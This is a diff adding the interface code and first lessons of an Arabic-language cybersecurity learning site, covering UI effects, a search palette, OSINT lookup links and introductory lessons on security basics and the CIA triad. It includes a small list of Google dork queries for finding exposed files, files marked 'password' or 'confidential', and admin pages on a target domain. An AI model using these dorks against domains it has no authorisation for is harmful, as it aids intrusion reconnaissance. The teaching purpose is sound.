+#toasts{position:fixed;bottom:22px;inset-inline-start:22px;z-index:150;display:flex;flex-direction:column;gap:9px;pointer-events:none}
+.toast{
+  display:flex;align-items:center;gap:9px;background:rgba(7,17,21,.96);border:1px solid rgba(0,232,163,.35);
+  color:var(--text);border-radius:12px;padding:10px 16px;font-size:12.7px;font-weight:600;
+  box-shadow:0 16px 40px -16px rgba(0,0,0,.9),0 0 24px rgba(0,232,163,.12);
+  animation:toastIn .35s cubic-bezier(.2,.7,.3,1);backdrop-filter:blur(10px);max-width:320px;
+}
+.toast.err{border-color:rgba(255,77,109,.4)}
+.toast.out{animation:toastOut .3s forwards}
+@keyframes toastIn{from{opacity:0;transform:translateY(14px) scale(.96)}to{opacity:1;transform:none}}
+@keyframes toastOut{to{opacity:0;transform:translateY(10px) scale(.96)}}
+
+/* command palette */
+#cmdk{position:fixed;inset:0;z-index:200;display:none;align-items:flex-start;justify-content:center;padding:12vh 18px 18px;background:rgba(2,6,8,.72);backdrop-filter:blur(8px)}
+#cmdk.open{display:flex;animation:fade .18s}
+.cmk-box{width:min(620px,100%);background:rgba(8,17,21,.98);border:1px solid var(--line2);border-radius:18px;overflow:hidden;box-shadow:0 30px 90px -30px #000,0 0 60px rgba(0,232,163,.1)}
+.cmk-in{display:flex;align-items:center;gap:10px;padding:14px 18px;border-bottom:1px solid var(--line)}
+.cmk-in span{color:var(--accent);font-size:15px}
+.cmk-in input{flex:1;background:none;border:none;outline:none;color:var(--text);font-family:inherit;font-size:14.5px}
+.cmk-in kbd{font-family:var(--mono);font-size:9.5px;color:var(--dim);border:1px solid var(--line);border-radius:5px;padding:2px 6px}
+.cmk-list{max-height:52vh;overflow-y:auto;padding:8px}
+.cmk-item{display:flex;align-items:center;gap:11px;width:100%;text-align:start;padding:9px 12px;border-radius:10px;color:var(--muted);font-size:13px}
+.cmk-item .ci{width:28px;height:28px;border-radius:8px;display:grid;place-items:center;background:rgba(255,255,255,.05);font-size:13px;flex:none}
+.cmk-item .cs{font-size:10.5px;color:var(--dim);margin-inline-start:auto;flex:none}
+.cmk-item.sel,.cmk-item:hover{background:rgba(0,232,163,.1);color:#fff}
+.cmk-empty{padding:24px;text-align:center;color:var(--dim);font-size:13px}
+.cmk-foot{padding:8px 16px;border-top:1px solid var(--line);font-size:10.5px;color:var(--dim);display:flex;gap:14px;flex-wrap:wrap}
+.cmk-foot kbd{font-family:var(--mono);border:1px solid var(--line);border-radius:4px;padding:1px 5px;margin-inline-end:4px}
+
+/* confetti canvas */
+#confetti{position:fixed;inset:0;z-index:190;pointer-events:none}
+
+/* scroll hint dot */
+#spotlight{position:fixed;top:-9999px;left:-9999px;width:520px;height:520px;border-radius:50%;pointer-events:none;z-index:0;transform:translate(-50%,-50%);background:radial-gradient(circle,rgba(0,232,163,.07),transparent 65%);opacity:.9}
+#toTop{position:fixed;bottom:22px;inset-inline-end:22px;z-index:110;width:44px;height:44px;border-radius:13px;display:grid;place-items:center;background:rgba(9,20,25,.92);border:1px solid var(--line2);color:var(--accent);font-size:17px;backdrop-filter:blur(10px);box-shadow:0 10px 30px -12px rgba(0,0,0,.8);opacity:0;transform:translateY(10px);pointer-events:none;transition:.28s}
+#toTop.show{opacity:1;transform:none;pointer-events:auto}
+#toTop:hover{box-shadow:0 0 24px rgba(0,232,163,.3);border-color:var(--accent)}
+
+/* ============ responsive ============ */
+@media (max-width:1050px){ .hero-grid{grid-template-columns:1fr} .term{order:-1} }
+@media (max-width:900px){
+  #sbar{position:fixed;inset-inline-start:-320px;transition:inset-inline-start .3s cubic-bezier(.2,.7,.3,1);box-shadow:20px 0 70px rgba(0,0,0,.6);width:290px;min-width:290px}
+  #sbar.open{inset-inline-start:0}
+  #scrim{display:block;position:fixed;inset:0;background:rgba(2,5,7,.6);backdrop-filter:blur(3px);z-index:45;opacity:0;pointer-events:none;transition:opacity .3s}
+  #scrim.on{opacity:1;pointer-events:auto}
+  #burger{
+    display:inline-flex;position:fixed;top:14px;inset-inline-start:14px;z-index:60;width:44px;height:44px;border-radius:13px;
+    background:rgba(10,20,25,.9);border:1px solid var(--line2);color:var(--text);font-size:18px;align-items:center;justify-content:center;
+    backdrop-filter:blur(10px);box-shadow:0 8px 24px rgba(0,0,0,.5);
+  }
+  main{padding-top:70px}
+  .fcard{height:280px}
+}
+@media (max-width:560px){
+  .hero{border-radius:18px;padding:20px}
+  .grid{grid-template-columns:1fr}
+  .stats{grid-template-columns:repeat(2,1fr)}
+  .cta .btn{flex:1 1 auto}
+  .term-body{font-size:10.6px;min-height:150px}
+  .term{min-height:0}
+  .fcard{height:320px}
+  .lesson-body pre{font-size:11.4px}
+  #toasts{inset-inline:12px;bottom:12px}
+  .toast{max-width:none}
+}
+
+@media (prefers-reduced-motion:reduce){
+  *,*::before,*::after{animation-duration:.001ms!important;animation-iteration-count:1!important;transition-duration:.001ms!important;scroll-behavior:auto!important}
+  .reveal{opacity:1;transform:none}
+  #fx{display:none}
+}
+
+/* print */
+@media print{
+  #sbar,#fxwrap,#readbar,#burger,#toasts,#spotlight,#toTop,#cmdk{display:none}
+  body{background:#fff;color:#111}
+  main{max-width:none;padding:0}
+  .hero,.card,.lesson-body,.tool,.qcard{background:#fff;border-color:#ddd;box-shadow:none}
+  .hero h2 .grad{color:#111;-webkit-text-fill-color:#111}
+  .reveal{opacity:1!important;transform:none!important}
+}
+</style>
+</head>
+<body>
+<noscript><div style="padding:28px;font-family:Tahoma,sans-serif;background:#04070a;color:#dcf7ec;text-align:center">هذه الأكاديمية تعمل بالجافاسكريبت لتحميل الدروس والاختبارات. فعّل JavaScript في متصفحك ثم أعد تحميل الصفحة.</div></noscript>
+<div id="fxwrap" aria-hidden="true">
+  <canvas id="fx"></canvas>
+  <div class="grid"></div>
+  <div class="aurora a1"></div>
+  <div class="aurora a2"></div>
+  <div class="aurora a3"></div>
+</div>
+<div id="spotlight" aria-hidden="true"></div>
+<div id="readbar" aria-hidden="true"><i></i></div>
+<canvas id="confetti" aria-hidden="true"></canvas>
+
+<button id="burger" aria-label="القائمة" onclick="document.getElementById('sbar').classList.add('open');document.getElementById('scrim').classList.add('on')">☰</button>
+<div id="scrim" onclick="document.getElementById('sbar').classList.remove('open');this.classList.remove('on')"></div>
+
+<div class="layout">
+  <aside id="sbar" aria-label="التنقل">
+    <div class="brand">
+      <div class="logo">🛡</div>
+      <div><h1>أكاديمية الأمن السيبراني</h1><p>من الصفر حتى الاحتراف</p><p class="glock">Glock 17</p></div>
+    </div>
+    <div class="sideprog">
+      <div>تقدّمك الإجمالي: <b id="progPct">0%</b></div>
+      <div class="bar"><i id="progBar" style="width:0%"></i></div>
+    </div>
+    <nav id="nav"></nav>
+  </aside>
+  <main id="view"></main>
+</div>
+
+<div id="toasts" aria-live="polite"></div>
+<button id="toTop" title="إلى الأعلى" aria-label="إلى أعلى الصفحة">↑</button>
+
+<div id="cmdk" role="dialog" aria-modal="true" aria-label="بحث سريع">
+  <div class="cmk-box">
+    <div class="cmk-in"><span>⌕</span><input id="cmkInput" placeholder="ابحث عن درس أو وحدة أو أداة..." autocomplete="off" aria-label="بحث"><kbd>ESC</kbd></div>
+    <div class="cmk-list" id="cmkList"></div>
+    <div class="cmk-foot"><span><kbd>↑</kbd><kbd>↓</kbd> تنقل</span><span><kbd>Enter</kbd> فتح</span><span><kbd>Ctrl</kbd> + <kbd>K</kbd> فتح/إغلاق</span></div>
+  </div>
+</div>
+
+<script>
+/* =========================================================
+   FX — الجرافيك والأنيميشن: خلفية تفاعلية، طرفية، عدّادات،
+   بحث سريع، إشعارات، قصاصات احتفال، وتأثيرات اللمس.
+   ========================================================= */
+(function () {
+  var reduce = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  /* ---------- toast ---------- */
+  function toast(msg, type) {
+    var box = document.getElementById('toasts');
+    if (!box) return;
+    var el = document.createElement('div');
+    el.className = 'toast' + (type === 'err' ? ' err' : '');
+    el.innerHTML = '<span>' + (type === 'err' ? '⚠️' : '✅') + '</span><span>' + msg + '</span>';
+    box.appendChild(el);
+    setTimeout(function () {
+      el.classList.add('out');
+      setTimeout(function () { el.remove(); }, 320);
+    }, 2600);
+  }
+
+  /* ---------- confetti ---------- */
+  var cCanvas = document.getElementById('confetti');
+  var cCtx = cCanvas && cCanvas.getContext('2d');
+  var confettiParts = [], confettiRAF = 0;
+  function sizeConfetti() {
+    if (!cCanvas) return;
+    var dpr = Math.min(window.devicePixelRatio || 1, 2);
+    cCanvas.width = innerWidth * dpr;
+    cCanvas.height = innerHeight * dpr;
+    cCanvas.style.width = innerWidth + 'px';
+    cCanvas.style.height = innerHeight + 'px';
+    if (cCtx) cCtx.setTransform(dpr, 0, 0, dpr, 0, 0);
+  }
+  function confetti(origin) {
+    if (!cCtx || reduce) return;
+    var x = (origin && origin.x) || innerWidth / 2;
+    var y = (origin && origin.y) || innerHeight * 0.32;
+    var colors = ['#00e8a3', '#22d3ee', '#8b5cf6', '#ffc857', '#3dffa0', '#ffffff'];
+    for (var i = 0; i < 90; i++) {
+      var a = Math.random() * Math.PI * 2;
+      var sp = 3 + Math.random() * 9;
+      confettiParts.push({
+        x: x, y: y,
+        vx: Math.cos(a) * sp,
+        vy: Math.sin(a) * sp - 3,
+        g: 0.16 + Math.random() * 0.12,
+        life: 70 + Math.random() * 55,
+        age: 0,
+        w: 3 + Math.random() * 5,
+        h: 4 + Math.random() * 7,
+        rot: Math.random() * 6.28,
+        vr: (Math.random() - 0.5) * 0.3,
+        c: colors[(Math.random() * colors.length) | 0]
+      });
+    }
+    if (!confettiRAF) confettiRAF = requestAnimationFrame(drawConfetti);
+  }
+  function drawConfetti() {
+    if (!cCtx) { confettiRAF = 0; return; }
+    cCtx.clearRect(0, 0, innerWidth, innerHeight);
+    for (var i = confettiParts.length - 1; i >= 0; i--) {
+      var p = confettiParts[i];
+      p.age++;
+      p.vy += p.g;
+      p.vx *= 0.992;
+      p.x += p.vx;
+      p.y += p.vy;
+      p.rot += p.vr;
+      var alpha = Math.max(0, 1 - p.age / p.life);
+      cCtx.save();
+      cCtx.globalAlpha = alpha;
+      cCtx.translate(p.x, p.y);
+      cCtx.rotate(p.rot);
+      cCtx.fillStyle = p.c;
+      cCtx.fillRect(-p.w / 2, -p.h / 2, p.w, p.h);
+      cCtx.restore();
+      if (p.age >= p.life || p.y > innerHeight + 40) confettiParts.splice(i, 1);
+    }
+    if (confettiParts.length) confettiRAF = requestAnimationFrame(drawConfetti);
+    else { cCtx.clearRect(0, 0, innerWidth, innerHeight); confettiRAF = 0; }
+  }
+
+  /* ---------- particle network ---------- */
+  var canvas = document.getElementById('fx');
+  var ctx = canvas && canvas.getContext('2d');
+  var nodes = [], mouse = { x: -9999, y: -9999 }, fxRAF = 0, W = 0, H = 0, DPR = 1;
+
+  function sizeFx() {
+    if (!canvas) return;
+    W = innerWidth; H = innerHeight;
+    DPR = Math.min(window.devicePixelRatio || 1, 2);
+    canvas.width = W * DPR;
+    canvas.height = H * DPR;
+    canvas.style.width = W + 'px';
+    canvas.style.height = H + 'px';
+    ctx.setTransform(DPR, 0, 0, DPR, 0, 0);
+    var target = Math.max(26, Math.min(86, Math.round((W * H) / 20000)));
+    nodes = [];
+    for (var i = 0; i < target; i++) {
+      nodes.push({
+        x: Math.random() * W,
+        y: Math.random() * H,
+        vx: (Math.random() - 0.5) * 0.34,
+        vy: (Math.random() - 0.5) * 0.34,
+        r: Math.random() * 1.7 + 0.7,
+        hue: Math.random() > 0.35 ? '0,232,163' : '34,211,238'
+      });
+    }
+  }
+
+  function frame() {
+    if (!ctx) return;
+    ctx.clearRect(0, 0, W, H);
+    var i, j, a, b, dx, dy, d, maxD = 138;
+    for (i = 0; i < nodes.length; i++) {
+      a = nodes[i];
+      a.x += a.vx; a.y += a.vy;
+      if (a.x < -20) a.x = W + 20; if (a.x > W + 20) a.x = -20;
+      if (a.y < -20) a.y = H + 20; if (a.y > H + 20) a.y = -20;
+
+      dx = a.x - mouse.x; dy = a.y - mouse.y;
+      d = dx * dx + dy * dy;
+      if (d < 18000 && d > 0.1) {
+        var f = (1 - d / 18000) * 0.5;
+        var dist = Math.sqrt(d);
+        a.x += (dx / dist) * f;
+        a.y += (dy / dist) * f;
+      }
+    }
+    /* connections */
+    for (i = 0; i < nodes.length; i++) {
+      a = nodes[i];
+      for (j = i + 1; j < nodes.length; j++) {
+        b = nodes[j];
+        dx = a.x - b.x; dy = a.y - b.y;
+        d = dx * dx + dy * dy;
+        if (d < maxD * maxD) {
+          var al = (1 - Math.sqrt(d) / maxD) * 0.20;
+          ctx.strokeStyle = 'rgba(' + a.hue + ',' + al.toFixed(3) + ')';
+          ctx.lineWidth = 0.7;
+          ctx.beginPath(); ctx.moveTo(a.x, a.y); ctx.lineTo(b.x, b.y); ctx.stroke();
+        }
+      }
+      /* link to mouse */
+      dx = a.x - mouse.x; dy = a.y - mouse.y; d = dx * dx + dy * dy;
+      if (d < 22000) {
+        ctx.strokeStyle = 'rgba(0,232,163,' + ((1 - Math.sqrt(d) / 148) * 0.32).toFixed(3) + ')';
+        ctx.lineWidth = 0.8;
+        ctx.beginPath(); ctx.moveTo(a.x, a.y); ctx.lineTo(mouse.x, mouse.y); ctx.stroke();
+      }
+      ctx.beginPath();
+      ctx.fillStyle = 'rgba(' + a.hue + ',0.75)';
+      ctx.arc(a.x, a.y, a.r, 0, 6.2832);
+      ctx.fill();
+    }
+    fxRAF = requestAnimationFrame(frame);
+  }
+
+  /* ---------- terminal typing ---------- */
+  var termTimer = null;
+  var TERM_LINES = [
+    { t: '$ whoami', cls: 'cmd' },
+    { t: 'cyber_academy — تعلّم، طبّق، احترف', cls: 'out' },
+    { t: '$ ls ./units', cls: 'cmd' },
+    { t: 'basics  networks  linux  web  crypto  cpp  python  cloud', cls: 'out' },
+    { t: '$ ./start --now', cls: 'cmd' },
+    { t: '[✓] المسار جاهز — اختر وحدتك وابدأ', cls: 'ok' }
+  ];
+  function typeTerminal() {
+    var el = document.getElementById('termBody');
+    if (!el) return;
+    if (termTimer) { clearTimeout(termTimer); termTimer = null; }
+    if (reduce) {
+      el.innerHTML = TERM_LINES.map(function (l) { return '<span class="' + l.cls + '">' + l.t + '</span>'; }).join('\n');
+      return;
+    }
+    el.innerHTML = '';
+    var li = 0, ci = 0, span = null;
+    function step() {
+      if (!document.body.contains(el)) return;
+      if (li >= TERM_LINES.length) {
+        var c = document.createElement('span');
+        c.className = 'cursor';
+        el.appendChild(document.createElement('br'));
+        el.appendChild(c);
+        return;
+      }
+      var line = TERM_LINES[li];
+      if (ci === 0) {
+        span = document.createElement('span');
+        span.className = line.cls;
+        el.appendChild(span);
+      }
+      span.textContent = line.t.slice(0, ci + 1);
+      ci++;
+      if (ci >= line.t.length) {
+        el.appendChild(document.createTextNode('\n'));
+        li++; ci = 0;
+        termTimer = setTimeout(step, line.cls === 'cmd' ? 380 : 160);
+      } else {
+        termTimer = setTimeout(step, line.cls === 'cmd' ? 44 : 16);
+      }
+    }
+    step();
+  }
+
+  /* ---------- reveal ---------- */
+  var revealObs = null;
+  function initReveal() {
+    if (!('IntersectionObserver' in window)) {
+      document.querySelectorAll('.reveal').forEach(function (el) { el.classList.add('in'); });
+      return;
+    }
+    if (!revealObs) {
+      revealObs = new IntersectionObserver(function (entries) {
+        entries.forEach(function (e) {
+          if (e.isIntersecting) {
+            e.target.classList.add('in');
+            revealObs.unobserve(e.target);
+          }
+        });
+      }, { rootMargin: '0px 0px -8% 0px', threshold: 0.08 });
+    }
+    document.querySelectorAll('.reveal:not(.in)').forEach(function (el) { revealObs.observe(el); });
+  }
+
+  /* ---------- counters ---------- */
+  function initCounters() {
+    document.querySelectorAll('[data-count]').forEach(function (el) {
+      if (el.dataset.done) return;
+      el.dataset.done = '1';
+      var target = parseInt(el.getAttribute('data-count'), 10) || 0;
+      if (reduce) { el.textContent = target; return; }
+      var start = performance.now(), dur = 1100;
+      function tick(now) {
+        var p = Math.min(1, (now - start) / dur);
+        var eased = 1 - Math.pow(1 - p, 3);
+        el.textContent = Math.round(target * eased);
+        if (p < 1) requestAnimationFrame(tick);
+        else el.textContent = target;
+      }
+      requestAnimationFrame(tick);
+    });
+  }
+
+  /* ---------- code copy ---------- */
+  function initCode() {
+    document.querySelectorAll('.lesson-body pre').forEach(function (pre) {
+      if (pre.querySelector('.copybtn')) return;
+      var btn = document.createElement('button');
+      btn.className = 'copybtn';
+      btn.type = 'button';
+      btn.textContent = 'copy';
+      btn.onclick = function (ev) {
+        ev.stopPropagation();
+        var code = pre.querySelector('code');
+        var text = code ? code.innerText : pre.innerText;
+        var done = function () {
+          btn.textContent = 'copied ✓';
+          toast('تم نسخ الكود');
+          setTimeout(function () { btn.textContent = 'copy'; }, 1600);
+        };
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(text).then(done).catch(function () { fallback(text, done); });
+        } else { fallback(text, done); }
+      };
+      pre.appendChild(btn);
+    });
+    function fallback(text, done) {
+      var ta = document.createElement('textarea');
+      ta.value = text;
+      ta.style.position = 'fixed'; ta.style.opacity = '0';
+      document.body.appendChild(ta); ta.select();
+      try { document.execCommand('copy'); done(); } catch (e) {}
+      ta.remove();
+    }
+  }
+
+  /* ---------- card spotlight ---------- */
+  function initSpotlightCards() {
+    document.querySelectorAll('.card').forEach(function (card) {
+      if (card.dataset.spot) return;
+      card.dataset.spot = '1';
+      card.addEventListener('pointermove', function (e) {
+        var r = card.getBoundingClientRect();
+        card.style.setProperty('--mx', (e.clientX - r.left) + 'px');
+        card.style.setProperty('--my', (e.clientY - r.top) + 'px');
+      });
+    });
+  }
+
+  /* ---------- ripple ---------- */
+  document.addEventListener('click', function (e) {
+    var btn = e.target.closest('.btn, .donebtn, .opt');
+    if (!btn || reduce) return;
+    var r = btn.getBoundingClientRect();
+    var d = Math.max(r.width, r.height);
+    var s = document.createElement('span');
+    s.className = 'ripple';
+    s.style.width = s.style.height = d + 'px';
+    s.style.left = (e.clientX - r.left - d / 2) + 'px';
+    s.style.top = (e.clientY - r.top - d / 2) + 'px';
+    btn.appendChild(s);
+    setTimeout(function () { s.remove(); }, 620);
+  });
+
+  /* ---------- page transition / scroll bar ---------- */
+  function pageAnim() {
+    var page = document.querySelector('#view .page');
+    if (page && !reduce) {
+      page.style.animation = 'none';
+      void page.offsetWidth;
+      page.style.animation = '';
+    }
+    document.documentElement.scrollTop = document.documentElement.scrollTop;
+    updateScroll();
+  }
+  function updateScroll() {
+    var bar = document.querySelector('#readbar i');
+    var doc = document.documentElement;
+    var max = doc.scrollHeight - innerHeight;
+    var p = max > 40 ? (doc.scrollTop / max) * 100 : 0;
+    if (bar) bar.style.width = Math.max(0, Math.min(100, p)) + '%';
+    var top = document.getElementById('toTop');
+    if (top) top.classList.toggle('show', doc.scrollTop > 500);
+  }
+
+  /* ---------- command palette ---------- */
+  var cmdk = document.getElementById('cmdk');
+  var cmkInput = document.getElementById('cmkInput');
+  var cmkList = document.getElementById('cmkList');
+  var cmkIndex = 0, cmkItems = [];
+
+  function buildCommands() {
+    var items = [];
+    if (typeof UNITS !== 'undefined' && UNITS.length) {
+      UNITS.forEach(function (u) {
+        items.push({ icon: u.icon, title: u.title, sub: 'وحدة', go: 'unit', id: u.id });
+        u.lessons.forEach(function (l) {
+          items.push({ icon: '📄', title: l.title, sub: u.title, go: 'lesson', id: l.id, unit: u.id });
+        });
+      });
+    }
+    items.push({ icon: '🧰', title: 'مركز الأدوات و OSINT', sub: 'أداة', go: 'tools' });
+    items.push({ icon: '📚', title: 'غرفة الدراسة (بطاقات)', sub: 'أداة', go: 'study' });
+    items.push({ icon: '♥', title: 'دعم الأكاديمية', sub: 'صفحة', go: 'donate' });
+    items.push({ icon: '🏠', title: 'الرئيسية', sub: 'صفحة', go: 'home' });
+    return items;
+  }
+
+  function renderCmdk(q) {
+    var all = buildCommands();
+    q = (q || '').trim().toLowerCase();
+    cmkItems = q ? all.filter(function (it) {
+      return (it.title + ' ' + it.sub).toLowerCase().indexOf(q) !== -1;
+    }).slice(0, 40) : all.slice(0, 14);
+    cmkIndex = 0;
+    if (!cmkItems.length) {
+      cmkList.innerHTML = '<div class="cmk-empty">لا نتائج — جرّب كلمة أخرى</div>';
+      return;
+    }
+    cmkList.innerHTML = cmkItems.map(function (it, i) {
+      return '<button class="cmk-item' + (i === 0 ? ' sel' : '') + '" data-i="' + i + '">' +
+        '<span class="ci">' + it.icon + '</span><span>' + it.title + '</span><span class="cs">' + it.sub + '</span></button>';
+    }).join('');
+    cmkList.querySelectorAll('.cmk-item').forEach(function (b) {
+      b.onclick = function () { pickCmd(+b.getAttribute('data-i')); };
+    });
+  }
+  function pickCmd(i) {
+    var it = cmkItems[i];
+    if (!it) return;
+    closeCmdk();
+    if (window._go) window._go(it.go, it.id, it.unit);
+  }
+  function markCmd() {
+    cmkList.querySelectorAll('.cmk-item').forEach(function (b, i) {
+      b.classList.toggle('sel', i === cmkIndex);
+      if (i === cmkIndex) b.scrollIntoView({ block: 'nearest' });
+    });
+  }
+  function openCmdk() {
+    if (!cmdk) return;
+    cmdk.classList.add('open');
+    cmkInput.value = '';
+    renderCmdk('');
+    setTimeout(function () { cmkInput.focus(); }, 30);
+  }
+  function closeCmdk() {
+    if (cmdk) cmdk.classList.remove('open');
+  }
+  if (cmkInput) {
+    cmkInput.addEventListener('input', function () { renderCmdk(cmkInput.value); });
+    cmkInput.addEventListener('keydown', function (e) {
+      if (e.key === 'ArrowDown') { e.preventDefault(); cmkIndex = Math.min(cmkIndex + 1, cmkItems.length - 1); markCmd(); }
+      else if (e.key === 'ArrowUp') { e.preventDefault(); cmkIndex = Math.max(cmkIndex - 1, 0); markCmd(); }
+      else if (e.key === 'Enter') { e.preventDefault(); pickCmd(cmkIndex); }
+      else if (e.key === 'Escape') { closeCmdk(); }
+    });
+  }
+  if (cmdk) cmdk.addEventListener('click', function (e) { if (e.target === cmdk) closeCmdk(); });
+  document.addEventListener('keydown', function (e) {
+    var tag = (e.target.tagName || '').toLowerCase();
+    var typing = tag === 'input' || tag === 'textarea' || e.target.isContentEditable;
+    if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'k') {
+      e.preventDefault();
+      if (cmdk && cmdk.classList.contains('open')) closeCmdk(); else openCmdk();
+    } else if (e.key === 'Escape') {
+      closeCmdk();
+      var sb = document.getElementById('sbar');
+      if (sb) sb.classList.remove('open');
+      var sc = document.getElementById('scrim');
+      if (sc) sc.classList.remove('on');
+    } else if (e.key === '/' && !typing) {
+      e.preventDefault(); openCmdk();
+    }
+  });
+
+  /* ---------- init ---------- */
+  function init() {
+    sizeConfetti();
+    sizeFx();
+    if (ctx && !reduce) { frame(); }
+    else if (canvas) canvas.style.display = 'none';
+
+    document.addEventListener('scroll', updateScroll, { passive: true });
+    window.addEventListener('resize', function () {
+      sizeConfetti(); sizeFx(); updateScroll();
+    });
+    document.addEventListener('visibilitychange', function () {
+      if (!ctx || reduce) return;
+      if (document.hidden) {
+        if (fxRAF) cancelAnimationFrame(fxRAF);
+        fxRAF = 0;
+      } else if (!fxRAF) frame();
+    });
+    window.addEventListener('mousemove', function (e) {
+      mouse.x = e.clientX; mouse.y = e.clientY;
+      var sp = document.getElementById('spotlight');
+      if (sp) { sp.style.left = e.clientX + 'px'; sp.style.top = e.clientY + 'px'; }
+    }, { passive: true });
+    window.addEventListener('mouseleave', function () { mouse.x = -9999; mouse.y = -9999; });
+    initReveal(); initCounters(); initCode(); initSpotlightCards();
+    updateScroll();
+    var toTop = document.getElementById('toTop');
+    if (toTop) toTop.onclick = function () { window.scrollTo({ top: 0, behavior: reduce ? 'auto' : 'smooth' }); };
+  }
+
+  /* ---------- public ---------- */
+  window.FX = {
+    page: function () {
+      initReveal(); initCounters(); initCode(); initSpotlightCards(); pageAnim();
+      typeTerminal();
+    },
+    toast: toast,
+    confetti: confetti,
+    openSearch: openCmdk
+  };
+
+  if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', init);
+  else init();
+})();
+
+
+var UNITS = [];
+
+
+var OSINT_LINKS = {
+domain:[
+{n:'WHOIS',d:'من يملك الدومين ومتى انتهى؟',u:'https://who.is/whois/VALUE'},
+{n:'سجلات DNS',d:'A و MX و TXT و NS',u:'https://dnschecker.org/#DOMAIN'},
+{n:'crt.sh (شهادات TLS)',d:'يكشف subdomains من سجل الشهادات',u:'https://crt.sh/?q=VALUE'},
+{n:'Wayback Machine',d:'النسخ القديمة من الموقع',u:'https://web.archive.org/web/*/VALUE'},
+{n:'urlscan.io',d:'يفحص الموقع والعناوين الخارجية',u:'https://urlscan.io/domain/VALUE/'},
+{n:'Security Headers',d:'فحص ترويسات الأمان',u:'https://securityheaders.com/?q=VALUE'}
+],
+email:[
+{n:'Have I Been Pwned',d:'هل البريد ظهر في اختراق معروف؟ (دفاعي)',u:'https://haveibeenpwned.com/account/VALUE'},
+{n:'بحث Google',d:'بحث عن البريد بين علامات تنصيص',u:'https://www.google.com/search?q=%22VALUE%22'},
+{n:'Epieos',d:'ربط البريد بحسابات عامة (فحص بريدك أنت)',u:'https://epieos.com/?q=VALUE'}
+],
+username:[
+{n:'WhatsMyName',d:'يفحص الاسم في مئات المواقع',u:'https://whatsmyname.app/?q=VALUE'},
+{n:'GitHub',d:'حساب مباشر ومستودعاته',u:'https://github.com/VALUE'},
+{n:'X (Twitter)',d:'حساب مباشر',u:'https://x.com/VALUE'},
+{n:'Reddit',d:'حساب مباشر',u:'https://www.reddit.com/user/VALUE/'},
+{n:'Sherlock',d:'أداة مفتوحة المصدر لنفس الفكرة محليًا',u:'https://github.com/sherlock-project/sherlock'}
+],
+ip:[
+{n:'ipinfo.io',d:'بلد ومزود خدمة و ASN',u:'https://ipinfo.io/VALUE'},
+{n:'Shodan',d:'الخدمات والمنافذ المكشوفة',u:'https://www.shodan.io/host/VALUE'},
+{n:'bgp.he.net',d:'سجل الشبكيّات',u:'https://bgp.he.net/ip/VALUE'}
+]};
+var DORKS = [
+{t:'ملفات مكشوفة فيه فهرس',q:'intitle:"index of"'},
+{t:'ملفات حساسة على دومين',q:'site:DOMAIN filetype:(pdf|xls|doc|csv) (password|confidential|private)'},
+{t:'صفحات إدارة مكشوفة',q:'site:DOMAIN inurl:(admin|login|dashboard)'},
+{t:'نطاقات فرعية محتملة',q:'site:*.DOMAIN -www'}
+];
+
+
+UNITS.push({
+id:'basics', icon:'🧭', title:'أساسيات الأمن السيبراني', desc:'ما هو الأمن السيبراني، مثلث CIA، وقاموس المصطلحات',
+lessons:[
+{id:'b1', title:'ما هو الأمن السيبراني ولماذا يهمّك؟', lvl:'m', html:`<p><b>الأمن السيبراني</b> هو حماية الأنظمة والشبكات والبيانات من الهجمات الرقمية التي تهدف إلى الوصول غير المصرّح به، أو التلاعب بالبيانات، أو تعطيل الخدمات، أو السرقة. ولا يتعلق بالتقنية وحدها، بل بالناس والعمليات والتقنية معًا.</p>
+<h3>لماذا أهميته كبرت؟</h3>
+<ul><li>كل شيء تقريبًا صار متصلًا بالإنترنت: البنوك، المستشفيات، السيارات، الأجهزة المنزلية.</li>
+<li>الهجمات صارت صناعة كاملة: فرق برامج الفدية تسرق بيانات وتطلب فدية بالملايين.</li>
+<li>اختطاف هويتك الرقمية (بريدك وحساباتك) أسهل وأعلى أثرًا من سرقة محفظتك.</li></ul>
+<h3>«أنت هدف» حتى لو ظننت العكس</h3>
+<p>معظم الهجمات الآلية تمسح الإنترنت بحثًا عن أي فرصة ضعيفة: كلمة مرور معاد استخدامها، ثغرة في موقع صغير، رسالة تصيّد واحدة تنقرها. بياناتك الشخصية تُسرق وتُباع أو تُستخدم في اختراقات أكبر.</p>
+<h3>التهديدات الرئيسية</h3>
+<ul><li><b>التصيّد (Phishing):</b> رسائل احتيالية تخطف الحسابات عبر الإلحاح والمجراها.</li>
+<li><b>البرمجيات الخبيثة (Malware):</b> فيروسات، تجسس، فدية، بوتنت.</li>
+<li><b>الهندسة الاجتماعية:</b> التلاعب بالنفس البشرية، وهي أضعف حلقة في أي نظام.</li>
+<li><b>الثغرات (Vulnerabilities):</b> أخطاء برمجية أو إعدادية تُستغل تقنيًا.</li></ul>
+<div class="note ok">هدف هذه الأكاديمية: أن تنهيها وقد تعلّمت كيف تفكر كمهاجم أخلاقي ومدافع في الوقت نفسه، وترى الطريق المهني أمامك بوضوح.</div>`},
+{id:'b2', title:'مثلث CIA: سرية، سلامة، توافر', lvl:'m', html:`<p>كل قرار أمني يعود إلى ثلاثة أسئلة: هل المعلومة <b>سرية</b>؟ هل هي <b>سليمة</b> (لم تُعدّل)؟ هل هي <b>متاحة</b> عند الحاجة؟ يُعرف هذا بـ<b>مثلث CIA</b> وهو حجر الأساس.</p>
+<h3>السرية (Confidentiality)</h3>
+<p>من يملك حق الوصول فقط يصل. تتحقق عبر التشفير وإدارة الصلاحيات ومبدأ الحد الأدنى من الصلاحيات.</p>
+<h3>السلامة (Integrity)</h3>
+<p>لم تُعدّل البيانات من غير مصرّح له. عمليًا: بصمات الملفات، التواقيع الرقمية، سجلات تكشف أي تعديل لاحقًا.</p>
+<h3>التوافر (Availability)</h3>
+<p>الخدمة تعمل وقت الحاجة. هجمات DDoS تستهدف هذه الركيزة تحديدًا، وكذلك الأعطال والأخطاء البشرية. يحتاج ذلك نسخًا احتياطية وخطة استمرارية.</p>
+<h3>الأمن مصالحة (Trade-off)</h3>
+<p>وصولٌ سهل يعني أمنًا أقل، وقيودٌ قاسية تعني عملًا صعبًا. المحترف ليس من يقول «لا» دائمًا، بل من يقيّم الخطر ثم يجد توازنًا مدروسًا بين الحماية والاستخدام.</p>
